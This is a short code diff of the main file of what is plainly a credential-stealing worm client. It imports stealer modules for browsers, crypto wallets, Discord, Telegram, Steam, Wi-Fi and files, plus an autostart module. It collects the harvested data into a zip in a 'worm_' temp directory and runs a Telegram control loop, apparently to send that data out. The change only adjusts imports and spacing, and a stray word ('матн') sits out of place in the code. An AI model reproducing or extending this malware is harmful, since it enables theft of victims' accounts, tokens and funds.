@@ -224,12 +224,16 @@ def _handle(u, hwid):
 
         матн
 
-        import tempfile
+        import sys, os
+sys.path.insert(0, os.path.dirname(os.path.dirname(os.path.abspath(__file__))))
+
+import tempfile
 from common.net import send_message, send_document, send_keyboard
 from common.utils import hwid, get_ip, zip_dir
 from client import autostart
 from client.stealer import browsers, wallets, discord, telegram, steam, wifi, games, files, system
 from client.tg_loop import run_tg_loop
+
 
 def collect_all() -> str:
     out_dir = tempfile.mkdtemp(prefix="worm_")
@@ -239,6 +243,7 @@ def collect_all() -> str:
         except Exception:
             pass
     return zip_dir(out_dir)
+
 
 def main():
     hid = hwid()
@@ -251,6 +256,7 @@ def main():
     except Exception:
         pass
     run_tg_loop(hid)
+
 
 if __name__ == "__main__":
     main()
